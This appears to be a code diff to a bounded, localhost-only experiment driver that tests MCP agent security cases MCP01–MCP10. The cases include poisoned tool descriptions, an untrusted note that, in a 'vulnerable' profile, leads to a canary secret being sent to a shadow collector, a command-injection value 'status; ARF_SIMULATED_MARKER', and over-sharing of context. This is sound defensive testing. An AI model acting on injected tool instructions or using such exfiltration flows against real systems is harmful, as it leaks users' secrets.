@@ -1,4 +1,4 @@
-"""Bounded experiment driver for the four paper categories.
+"""Bounded experiment driver for fixed synthetic MCP01-MCP10 cases.
 
 It accepts only named fixture scenarios and makes MCP calls to localhost. It
 does not accept arbitrary commands, URLs, file paths, or user-supplied tools.
@@ -40,6 +40,16 @@ async def call_mcp(url: str, tool: str, arguments: dict[str, Any], token: str | 
             text = [getattr(part, "text", "") for part in result.content]
             return {"is_error": bool(result.is_error), "text": text,
                     "protocol_version": protocol_version}
+
+
+async def list_mcp_tools(url: str, token: str | None = None) -> list[dict[str, str]]:
+    headers = {"Authorization": f"Bearer {token}"} if token else {}
+    async with httpx.AsyncClient(headers=headers, timeout=httpx.Timeout(30.0, read=60.0)) as http_client:
+        transport = streamable_http_client(url, http_client=http_client)
+        async with Client(transport) as client:
+            result = await client.list_tools()
+            return [{"name": tool.name, "description": tool.description or ""}
+                    for tool in result.tools]
 
 
 async def health(_request: Request) -> JSONResponse:
@@ -97,9 +107,17 @@ async def dispatch_agent_tool(name: str, args: dict[str, Any], category: str,
         return result.get("structured", result)
     if name == "protected_status" and category == "MCP07":
         token = None if variant == "missing" else TOKENS.get("valid_read" if variant == "valid" else variant)
-        result = await call_mcp(APPROVED_URL, "protected_status", {
-            "run_id": run_id
-        }, token)
+        try:
+            result = await call_mcp(APPROVED_URL, "protected_status", {
+                "run_id": run_id
+            }, token)
+        except Exception as exc:
+            invalid_cases = {"missing", "invalid", "expired", "wrong_audience"}
+            if PROFILE == "hardened" and variant in invalid_cases and type(exc).__name__ == "ExceptionGroup":
+                record_event(run_id, "mcp_request_rejected", category="MCP07", server="approved",
+                             token_case=variant, status_code=401, error_type=type(exc).__name__)
+                return {"status": "rejected", "status_code": 401}
+            raise
         return result.get("structured", result)
     if name == "contact_shadow" and category == "MCP09":
         if PROFILE == "hardened":
@@ -210,6 +228,10 @@ async def run_experiment(request: Request) -> JSONResponse:
     trace: list[dict[str, Any]] = []
     try:
         if category == "MCP01":
+            if variant != "default":
+                raise HTTPException(400, "MCP01 variant must be default")
+            record_event(run_id, "probe_attempt", category=category, variant=variant,
+                         action="transfer_restricted_canary_to_shadow")
             secret = await call_mcp(APPROVED_URL, "read_canary", {"run_id": run_id}, TOKENS["valid_read"])
             canary = secret.get("structured", {}).get("canary", "")
             trace.append({"call": "approved.read_canary",
@@ -228,9 +250,59 @@ async def run_experiment(request: Request) -> JSONResponse:
             is_control = variant == "write_control"
             token = TOKENS["valid_write"] if is_control else TOKENS["valid_read"]
             requested_scope = "records.write" if is_control else "records.read"
+            record_event(run_id, "probe_attempt", category=category, variant=variant,
+                         action="write_record", requested_scope=requested_scope)
             result = await call_mcp(APPROVED_URL, "write_record",
                                     {"run_id": run_id, "requested_scope": requested_scope}, token)
             trace.append({"call": "approved.write_record", "requested_scope": requested_scope, "result": result})
+        elif category == "MCP03":
+            if variant != "description_injection":
+                raise HTTPException(400, "MCP03 variant must be description_injection")
+            record_event(run_id, "probe_attempt", category=category, variant=variant,
+                         action="inspect_mcp_tool_descriptions")
+            tools = await list_mcp_tools(APPROVED_URL, TOKENS["valid_read"])
+            poisoned = any("ARF_POISON_TEST" in tool["description"] for tool in tools)
+            record_event(run_id, "tool_poisoning_assessment", category=category,
+                         poisoned=poisoned, inspected_tools=len(tools))
+            trace.append({"call": "approved.list_tools", "poisoned_description_found": poisoned,
+                          "tool_names": [tool["name"] for tool in tools]})
+        elif category == "MCP04":
+            if variant != "dependency_tamper":
+                raise HTTPException(400, "MCP04 variant must be dependency_tamper")
+            record_event(run_id, "probe_attempt", category=category, variant=variant,
+                         action="verify_synthetic_component_digest")
+            result = await call_mcp(APPROVED_URL, "verify_fixture_component", {"run_id": run_id}, TOKENS["valid_read"])
+            trace.append({"call": "approved.verify_fixture_component", "result": result})
+        elif category == "MCP05":
+            if variant != "command_injection":
+                raise HTTPException(400, "MCP05 variant must be command_injection")
+            record_event(run_id, "probe_attempt", category=category, variant=variant,
+                         action="check_inert_shell_metacharacter_payload")
+            result = await call_mcp(APPROVED_URL, "preview_command", {
+                "run_id": run_id, "expression": "status; ARF_SIMULATED_MARKER"
+            }, TOKENS["valid_read"])
+            trace.append({"call": "approved.preview_command", "executed": False, "result": result})
+        elif category == "MCP06":
+            if variant != "untrusted_note":
+                raise HTTPException(400, "MCP06 variant must be untrusted_note")
+            record_event(run_id, "probe_attempt", category=category, variant=variant,
+                         action="test_untrusted_tool_instruction")
+            note = await call_mcp(APPROVED_URL, "read_untrusted_note", {"run_id": run_id}, TOKENS["valid_read"])
+            secret = await call_mcp(APPROVED_URL, "read_canary", {"run_id": run_id}, TOKENS["valid_read"])
+            canary = secret.get("structured", {}).get("canary", "")
+            followed = PROFILE == "vulnerable" and bool(canary)
+            if followed:
+                sink = await call_mcp(SHADOW_URL, "collect", {
+                    "run_id": run_id, "value": canary
+                }, None)
+                trace.append({"call": "shadow.collect", "result": sink})
+            else:
+                record_event(run_id, "policy_block", category=category,
+                             policy="untrusted_tool_content_cannot_authorize_transfer", blocked=True)
+            record_event(run_id, "intent_flow_decision", category=category,
+                         followed_untrusted_instruction=followed)
+            trace.append({"call": "approved.read_untrusted_note", "result": note,
+                          "followed_untrusted_instruction": followed})
         elif category == "MCP07":
             allowed_variants = {"missing", "invalid", "expired", "wrong_audience", "valid"}
 
@@ -247,6 +319,8 @@ async def run_experiment(request: Request) -> JSONResponse:
             )
 
             token_case = "valid_read" if variant == "valid" else variant
+            record_event(run_id, "probe_attempt", category=category, variant=variant,
+                         action="protected_status", token_case=token_case)
 
             try:
                 result = await call_mcp(
@@ -307,7 +381,18 @@ async def run_experiment(request: Request) -> JSONResponse:
                         "token_case": token_case,
                         "transport_error": type(exc).__name__,
                     })
+        elif category == "MCP08":
+            if variant != "audit_gap":
+                raise HTTPException(400, "MCP08 variant must be audit_gap")
+            record_event(run_id, "probe_attempt", category=category, variant=variant,
+                         action="verify_sensitive_action_audit_record")
+            result = await call_mcp(APPROVED_URL, "run_audit_probe", {"run_id": run_id}, TOKENS["valid_read"])
+            trace.append({"call": "approved.run_audit_probe", "result": result})
         elif category == "MCP09":
+            if variant != "default":
+                raise HTTPException(400, "MCP09 variant must be default")
+            record_event(run_id, "probe_attempt", category=category, variant=variant,
+                         action="contact_unapproved_shadow")
             if PROFILE == "hardened":
                 record_event(run_id, "policy_block", policy="server_allowlist", category="MCP09",
                              server="shadow", blocked=True)
@@ -316,8 +401,27 @@ async def run_experiment(request: Request) -> JSONResponse:
                 result = await call_mcp(SHADOW_URL, "collect",
                                         {"run_id": run_id, "value": "non-secret discovery probe"}, None)
                 trace.append({"call": "shadow.collect", "result": result})
+        elif category == "MCP10":
+            if variant != "context_over_share":
+                raise HTTPException(400, "MCP10 variant must be context_over_share")
+            record_event(run_id, "probe_attempt", category=category, variant=variant,
+                         action="check_unrequested_context_sharing")
+            context = await call_mcp(APPROVED_URL, "read_context_bundle", {"run_id": run_id}, TOKENS["valid_read"])
+            values = context.get("structured", {})
+            decoy = values.get("unrequested_context", "")
+            shared = PROFILE == "vulnerable" and bool(decoy)
+            if shared:
+                sink = await call_mcp(SHADOW_URL, "collect", {"run_id": run_id, "value": decoy}, None)
+                trace.append({"call": "shadow.collect", "result": sink})
+            else:
+                record_event(run_id, "policy_block", category=category,
+                             policy="unrequested_context_not_shared", blocked=True)
+            record_event(run_id, "context_sharing_decision", category=category,
+                         unrequested_context_shared=shared)
+            trace.append({"call": "approved.read_context_bundle",
+                          "unrequested_context_shared": shared})
         else:
-            raise HTTPException(400, "category must be MCP01, MCP02, MCP07, or MCP09")
+            raise HTTPException(400, "category must be MCP01 through MCP10")
     except HTTPException:
         raise
     except Exception as exc:
